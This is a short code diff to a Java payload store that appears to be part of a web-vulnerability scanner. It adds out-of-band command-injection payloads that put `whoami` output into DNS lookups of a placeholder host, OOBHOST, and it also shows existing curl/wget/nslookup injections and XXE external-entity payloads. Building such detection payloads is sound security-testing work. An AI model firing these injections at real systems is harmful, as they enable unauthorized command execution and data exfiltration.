@@ -244,7 +244,11 @@ public final class PayloadStore {
         s.addOobGroup("OOB · Command Injection", List.of(
                 ";nslookup OOBHOST;", "|nslookup OOBHOST", "$(nslookup OOBHOST)", "`nslookup OOBHOST`",
                 ";curl http://OOBHOST;", "|curl http://OOBHOST", "; wget http://OOBHOST",
-                "& ping -n 1 OOBHOST", "; ping -c 1 OOBHOST"));
+                "& ping -n 1 OOBHOST", "; ping -c 1 OOBHOST",
+                // Exfil: command output becomes a subdomain in the DNS lookup (read it in the interaction).
+                "|| nslookup `whoami`.OOBHOST ||", "& nslookup `whoami`.OOBHOST &",
+                "; nslookup `whoami`.OOBHOST ;", "`nslookup \\`whoami\\`.OOBHOST`",
+                "$(nslookup $(whoami).OOBHOST)"));
         s.addOobGroup("OOB · XXE", List.of(
                 "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"http://OOBHOST/\">]><r>&x;</r>",
                 "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % p SYSTEM \"http://OOBHOST/x.dtd\"> %p;]><r/>"));
